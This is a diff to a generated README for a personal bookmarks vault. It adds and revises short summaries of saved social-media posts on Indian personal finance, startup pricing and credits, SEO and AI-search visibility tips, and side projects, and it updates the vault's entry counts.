   - **Essence:** OP recounts a successful early claim: a customer bought a Rs25L Niva Bupa policy in March 2025, then needed a nerve-ballooning procedure; early claims are normally rejected and pushed to reimbursement, but his team escalated to top management, who reviewed and accepted it, so the customer paid just Re1. His self-thread says his firm has built insurer claim-support channels for exactly this and that companies don't give cashless in early claims. Replies split between praise for the advisor and outrage - 'if the claim was genuine why approach top management?' - with commenters arguing social media pressure is what actually moves insurers.
   - **Takeaway:** Insightful look at how Indian health claims really get paid; the 'why is this not corruption' debate is the value.
   - 🏷 health insurance, claims, niva bupa, india finance, consumer rights
-- **[Axis Magnus: how to extract 15-20% rewards](https://x.com/AashishPunjabi1/status/1619953735777804290)** ⭐  
-  `Aashish Punjabi` · `2023-01-30` · `83 replies · 1.5K likes · 415.7K views`
-  - **Essence:** OP, unpaid, makes the case for the Axis Magnus card: it offers up to 15-20% rewards on spending and suits anyone earning over Rs18L as a primary card; the Rs10,000 + GST fee is offset by a Rs10K TataCliq voucher or domestic flight (he recommends the voucher), so you effectively pay GST only; ideal spend is Rs12-15L a year, though Rs5-6L including rent works. He does the math - 1 Edge Reward point per Rs16.66 means about 30,000 ER on Rs5L, convertible at 5:4 into 24,000 Vistara/SpiceJet miles (a BLR-BOM flight costs 4,500 CV points versus Rs4,500 cash fares) or Marriott Bonvoy - and shows how to max it: rent, groceries, bills and daily spend on the card (Swiggy, Amazon, instead of UPI) plus …
-  - **Takeaway:** Detailed Indian credit-card rewards teardown with real point-to-miles conversion math.
-  - 🏷 credit card, axis magnus, rewards, miles, india finance
 - **[Car-loan trick: lock 10 lakh in an FD and borrow 9 lakh as an overdraft instead](https://x.com/Mr_Vivekji/status/2113100715476516881)**  
   `VIVEK` · `2026-10-21` · `52 replies · 53 reposts · 435 likes · 682 bookmarks · 73.8K …`
   - **Essence:** Vivek argues that if you have 10 lakh in the bank you should not take a car loan. Keep the 10 lakh in an FD for 7 years at 6%, take a 9 lakh overdraft at 7%, and buy the car. His figures: FD maturity 15.17 lakh rupees, overdraft EMI 13,583 for 84 months, interest earned 5.17 lakh, interest paid 2.41 lakh, total gain 2.76 lakh. He says car loans carry higher rates and processing fees, while an overdraft costs about 1% more than the FD rate with no processing charge. The post quotes a debate on whether to take a loan when you can pay cash. Replies push back: you lose the liquidity that is the point of an FD, you pay interest on your own money while the FD interest is taxed, and many people …
@@ -2275,9 +2441,9 @@ and a one-line **takeaway** — you shouldn't need to click through to get the p
 
 <a id="startups-product-marketing"></a>
 
-## Startups, Product & Marketing (60)
+## Startups, Product & Marketing (65)
 
-<details><summary><b>Show 60 entries</b> — Founder content, growth/marketing tactics, product building, YC/startup programs, side projects, launch strategies</summary>
+<details><summary><b>Show 65 entries</b> — Founder content, growth/marketing tactics, product building, YC/startup programs, side projects, launch strategies</summary>
 
 - **[Technical writer pitch riding on a 'get your website cited by AI tools' article](https://x.com/Tech_girl/status/2105727717077405869)**  
   `Mari` · `2026-09-30` · `2 likes · 39.2K views · 11 bookmarks`
@@ -2433,7 +2599,7 @@ and a one-line **takeaway** — you shouldn't need to click through to get the p
   - 🏷 fundraising, linkedin-ads, vc, fomo, growth-hack
 - **[InstaBox prices agent cloud around a free 4 vCPU machine and cheap unit economics](https://x.com/hanghuang_/status/2112299795549143378)**  
   `Hang Huang` · `2026-10-19` · `123 replies · 7 reposts · 132 likes · 78 bookmarks · 6K …`
-  - **Essence:** Day 1 of InstaBox's 28-day 'test in prod' series is the pricing page: one free 4 vCPU / 8 GB machine with no usage limit, plus what Hang Huang calls the most competitive unit price on the market. He credits oversubscription and high utilization for the low cost, and explicitly copies Cloudflare's two principles - free users do QA and force a more intuitive product. 1,000 more invite codes go out; early users keep five free machines until Dec 1, and a Grok bot picks commenters to DM. The 123 replies are almost entirely invite-code begging and use-case pitches (Godot games, agent hosting), with little pricing scrutiny.
+  - **Essence:** Day 1 of InstaBox's 28-day 'test in prod' series is the pricing page: one free 4 vCPU / 8 GB machine with no usage limit, plus what Hang Huang calls the most competitive unit price on the market. He credits oversubscription and high utilization for the low cost, and explicitly copies Cloudflare's two principles - free users do QA and force a more intuitive product. 1,000 more invite codes go out; early users kept five free machines until 1 Dec 2026, and that offer has now ended, and a Grok bot picks commenters to DM. The 123 replies are almost entirely invite-code begging and use-case pitches (Godot games, agent hosting), with little pricing scrutiny.
   - **Takeaway:** A candid look at pricing dev infra around a generous free tier and utilization economics - useful as a pricing-strategy read, not as independent proof of the 'best unit price' claim.
   - **Try it:** [instabox.sh/pricing](https://instabox.sh/pricing) · [instabox.sh/blog/instabox-pricing](https://instabox.sh/blog/instabox-pricing) · [instabox.sh](https://instabox.sh/)
   - 🏷 instabox, cloud-computers, pricing, free-tier, ai-agents
@@ -2445,7 +2611,7 @@ and a one-line **takeaway** — you shouldn't need to click through to get the p
   - 🏷 seo, opus-5-5, rerun, automation, growth
 - **[The SaaS directory playbook: seven high-authority listings that feed AI discovery](https://x.com/tarasshyn/status/2111078201090777406)** ⭐  
   `Taras` · `2026-10-16` · `9 replies · 5 reposts · 128 likes · 312 bookmarks · 13.6K …`
-  - **Essence:** Taras spent a week publishing a chain of seven 'visibility hack' posts, each quoting the previous one: Zapier (REST integration, ~3-day approval), the Official MCP Registry (DNS TXT ownership proof, no review queue, and the list hundreds of directories and clients pull from), the Claude Community directory (needs a two-seat Teams plan at $40/mo and is noindex), Vercel Connectors, Glama (auto-imports registry entries, grades tool descriptions, health-checks listings), Smithery (27,000+ servers, gateway trials, dofollow link) and ClawHub (OpenClaw's skill registry, security-audited, dofollow). The shared prerequisite is a live remote MCP server or API. Replies report Zapier approving in three …
+  - **Essence:** Taras spent a week publishing a chain of seven 'visibility hack' posts, each quoting the previous one: Zapier (REST integration, ~3-day approval), the Official MCP Registry (DNS TXT ownership proof, no review queue, and the list hundreds of directories and clients pull from), the Claude Community directory (needs a two-seat Teams plan at $40/mo and is noindex), Vercel Connectors, Glama (auto-imports registry entries, grades tool descriptions, health-checks listings), Smithery (27,000+ servers, gateway trials, dofollow link; its MCP Proxy and managed identity shut down on 31 Oct 2026, and its submit page now returns Not found) and ClawHub (OpenClaw's skill registry, security-audited …
   - **Takeaway:** One consolidated playbook instead of seven near-identical posts: publish a real MCP server, land the Official Registry first, then cascade to the directories that matter and skip the noindex ones.
   - **Try it:** [developer.zapier.com](https://developer.zapier.com/) · [registry.modelcontextprotocol.io](https://registry.modelcontextprotocol.io/) · [claude.ai/directory/manage](https://claude.ai/directory/manage) · [vercel.com/connect/browse](https://vercel.com/connect/browse)
   - 🏷 mcp, directories, seo, saas-growth, backlinks
@@ -2563,7 +2729,7 @@ and a one-line **takeaway** — you shouldn't need to click through to get the p
 - **[Publish a CLI to npm for automatic listings on Libraries.io and more (DR 75)](https://x.com/tarasshyn/status/2112893275933741142)**  
   `Taras` · `2026-10-20` · `3 replies · 1 reposts · 82 likes · 177 bookmarks · 7.9K …`
   - **Essence:** Taras says another visibility hack for a SaaS is to create a CLI, because npm directories such as Libraries.io (DR 75) pick it up automatically. Step 1: have a public API. Step 2: wrap it in a small CLI with a login command that takes an API key and one command per main action (ask Claude to write it). Step 3: fill in name, description, keywords, homepage and repository in package.json. Step 4: run npm publish --access public. It is then picked up by npm.io, Libraries.io, jsDelivr, Google's deps.dev and others, and some customers prefer a CLI to an API or MCP. Replies agree and add MCP servers as another listing route. In the replies, an Ahrefs account says it is releasing a preview of DR4 …
-  - **Takeaway:** A small CLI is cheap distribution. The DR scores quoted across the series may shift after Ahrefs rolls out DR4 on 1 Dec 2026.
+  - **Takeaway:** A small CLI is cheap distribution. Ahrefs DR4 replaced DR3 on 1 Dec 2026, so the DR scores quoted across the series can be out of date.
   - **Try it:** [libraries.io](https://libraries.io/)
   - 🏷 cli, npm, backlinks, ahrefs, dr4
 - **[A list of 724 mostly free backlink opportunities](https://x.com/2whazzuup/status/2112291036315709828)**  
@@ -2598,6 +2764,35 @@ and a one-line **takeaway** — you shouldn't need to click through to get the p
   - **Essence:** Noel Ceta says a site went from 5 clicks a month to 21,540 in the first 16 days of November, while, he says, his feed is full of sites down 80% or more after Google's core update (started 10 Nov). His steps: (1) make the exact search phrase the H1 and title, turn H2s into questions and add an FAQ (10 to 17 questions). (2) Fix the basics first: one H1 per page (one page had 11), real links in menus, prerendered pages (response time from 0.5s+ to 0.1-0.2s). (3) Remove duplicate pages (22 product pages shared one title) and redirect the old URLs. (4) One page per comparison search, all built to one spec (136 pages, 8 sections, 6 FAQs, 8+ internal links). (5) Build hubs (16 hubs, 1,500-1,900 …
   - **Takeaway:** Sound on-page SEO basics, but the headline number is unverified. Use the steps, not the claim.
   - 🏷 seo, google-core-update, programmatic-seo, playbook
+- **[Macrogrants: $500 to $25K grants by text message, with no application form](https://x.com/AroraBhavyam/status/2130164719290130586)** ⭐  
+  `Bhavyam Arora` · `2026-12-08` · `35 replies · 58 reposts · 698 likes · 1,263 bookmarks · …`
+  - **Essence:** Bhavyam Arora describes Macrogrants, a program by Will Depue, an ex-OpenAI researcher. It gives grants of $500 to $25K. You need no pitch deck, form or warm intro. You email or text a short description of your project. A rough budget or a link to past work is enough. Approvals take a day or two. The macrogrants.com site says it is a California 501(c)(3) public charity. It also helps with fundraising, technical work, introductions and attention. The first program is Claudestronomy. The tweet says it has a $50K pool for people who use AI agents on public sky data. The claudestronomy.com page now says $100,000. First-timers are welcome. Replies are positive. Three readers say they sent an …
+  - **Takeaway:** A fast, low-friction grant for small builders. No deadline is stated, so apply early while the pool is open.
+  - **Try it:** [macrogrants.com](https://macrogrants.com/) · [claudestronomy.com](https://claudestronomy.com/)
+  - 🏷 grants, funding, macrogrants, claudestronomy, will-depue
+- **[A list of free startup credits: Devin, Grok, Claude for OSS, Cloudflare, AWS, Vercel, Neon and more](https://x.com/nex_ify/status/2129950509200986403)** ⭐  
+  `Nexx` · `2026-12-07` · `17 replies · 55 reposts · 559 likes · 1,030 bookmarks · …`
+  - **Essence:** Nexx lists companies that give free startup credits, AI tools and perks. Some are worth thousands of dollars. AI and developer tools: Devin, Grok builders, Qoder, Claude for OSS and Kimi for Science. Kimi had a deadline of 8 Dec. That date passed. Cloud and infrastructure: Google Cloud, Cloudflare, AWS Activate, NVIDIA, Microsoft, Super Protocol, Together AI, Neon, Vercel and Yandex Cloud. Other perks: CoFound Partners (US, UK and Canada only), xAI credits, PostHog, Notion and the GitHub Startup Program. Three directories are at the end: startupcredits.fyi, startupcreds.com and founden.ai. The post ends with 'save this list'. Replies are thanks, one question about the minimum requirements …
+  - **Takeaway:** A one-page index of startup credit programs. Each program has its own eligibility rules, so check them before you apply.
+  - **Try it:** [devin.ai/startups](https://devin.ai/startups) · [grok.com/builders](https://grok.com/builders) · [qoder.com/open-source-activity](https://qoder.com/open-source-activity) · [claude.com/contact-sales/claude-for-oss](https://claude.com/contact-sales/claude-for-oss)
+  - 🏷 startup-credits, free-credits, cloud, ai-tools, perks
+- **[Skye: live 3D radar of 8 Indian airports built from free ADS-B feeds](https://x.com/flick__23/status/2128521152884842749)**  
+  `Venkatesh Dhongadi` · `2026-12-03` · `33 replies · 32 reposts · 357 likes · 403 bookmarks · 63.3K …`
+  - **Essence:** Venkatesh Dhongadi built Skye after his mother was stuck at BLR airport with no delay updates. Gate screens do not show if a plane is still 200 miles away or on the taxiway. Skye shows eight Indian airports live in 3D, with real traffic, live weather and 60 NM and 250 NM radar. The airports are BLR, DEL, BOM, HYD, MAA, CCU, COK and AMD. In the thread, he explains the backend. It merges the free community ADS-B feeds from adsb.fi, adsb.lol and OpenSky by aircraft ICAO hex. It classifies the flight phase as parked, taxi, takeoff or cruise. It tracks parked gates from OpenStreetMap airport layouts and adds live METAR weather. He has not decided on open source and plans a thread about the …
+  - **Takeaway:** A good model for a data-merge side project with a clear user need. The ADS-B sources are free to use for your own version.
+  - **Try it:** [skyelive.netlify.app](https://skyelive.netlify.app/) · [adsb.fi](https://adsb.fi/) · [adsb.lol](https://adsb.lol/) · [tinysfo.com](https://tinysfo.com/)
+  - 🏷 side-project, ads-b, aviation, 3d, india
+- **[SEO reminder: list your brand profiles under sameAs in Organization schema to help Google find your …](https://x.com/tarasshyn/status/2128204729679233100)**  
+  `Taras` · `2026-12-02` · `16 replies · 24 reposts · 629 likes · 1,306 bookmarks · …`
+  - **Essence:** Taras tells you to put a list of profile links in the sameAs field of your Organization schema. He says it helps Google establish your entity and your KGMID (Knowledge Graph machine ID). The list of links is in an image, so read the image for the exact sites. Replies give practical views. One SEO says it is a slow burn, but once Google knows a brand across the web, it gives a boost. Another added Crunchbase and Slashdot last month and asks if Wikidata moved the result. A law-firm SEO attaches every profile, such as Avvo, Justia and FindLaw, to build authority on high-ranking sites. One reader asks if it really works. No reply shows measured proof.
+  - **Takeaway:** A cheap schema change that takes minutes. Add the profile URLs you own, then check if your brand panel changes.
+  - 🏷 seo, schema-org, sameas, knowledge-graph, entity
+- **[An AEO checklist of about 60 tasks to win answers in ChatGPT, Claude, Gemini and Perplexity](https://x.com/spreadjam/status/2126441489412808894)** ⭐  
+  `jam` · `2026-11-27` · `258 replies · 202 reposts · 2,806 likes · 10.2K bookmarks · …`
+  - **Essence:** The post answers 'we can handle AEO ourselves' with a long task list. Find what buyers ask ChatGPT. Pull questions from sales calls, support tickets and Reddit. Run hundreds of questions across ChatGPT, Claude, Gemini, Perplexity and Google AI, and compare API answers with the consumer apps. Test other countries. Track mentions, citations and recommendations separately, and compute share of voice. Save every URL that AI cites and find the domains that dominate your niche. Fix crawler blocks in robots.txt and Cloudflare, make pages work without JavaScript, check server logs for AI bots, and keep pricing readable by crawlers. Write honest comparisons and publish original data. A devtool …
+  - **Takeaway:** A useful audit list, but also an ad for a paid tool. Use it as a checklist and decide which tasks to run yourself.
+  - **Try it:** [spreadjam.com](https://spreadjam.com/)
+  - 🏷 aeo, geo, seo, ai-search, checklist
 - **[I built ThreadLens: upload a chat export and see the patterns in any argument](https://www.linkedin.com/feed/update/urn:li:activity:7467073714950434816)**  
   `Vipul Bajaj` · `2026-06-01` · `♥44 · 4 comments`
   - **Essence:** Vipul tells the origin story of ThreadLens: a friend emerged from a fight absolutely sure she was right because she only had screenshots, so he had her drop a full chat export into what he'd been building — and seeing every message and gap, not just her selected ones, changed her view in twenty minutes. The product takes WhatsApp, Telegram or iMessage exports, runs entirely in the browser with no account, and shows who messages first, who waits longer, who apologizes more and who escalates, with an optional AI that only sees what you ask about; it's free. The four replies are light praise and a joke he leans into — 'every group chat has someone who remembers every message and someone who …
@@ -2887,7 +3082,7 @@ bookmarks-vault/                  ← also an Obsidian vault (open this folder i
 ├── README.md                     ← you are here (generated)
 ├── Home.md                       ← Obsidian dashboard (generated)
 ├── Categories/*.md               ← 14 category index notes
-├── Entries/*.md                  ← 484 bookmark notes, one per entry (frontmatter + tags)
+├── Entries/*.md                  ← 517 bookmark notes, one per entry (frontmatter + tags)
 ├── Bookmarks_Categorized.xlsx    ← the full workbook: README + Master Index + a sheet per category
 ├── category_taxonomy.json        ← the fixed category list used for sorting
 ├── data/
@@ -2921,5 +3116,5 @@ python scripts/generate_obsidian.py    # rows → Home.md + Categories/ + Entrie
 ```
 
 _Extraction: Ego browser automation over X Bookmarks, Reddit Saved and LinkedIn Saved Posts._
-_Coverage: 441 X bookmarks (5 original tweets now deleted — flagged in their entries), all Reddit
+_Coverage: 474 X bookmarks (5 original tweets now deleted — flagged in their entries), all Reddit
 saved items, and all LinkedIn saved posts. Replies captured are the top ~15 per thread._
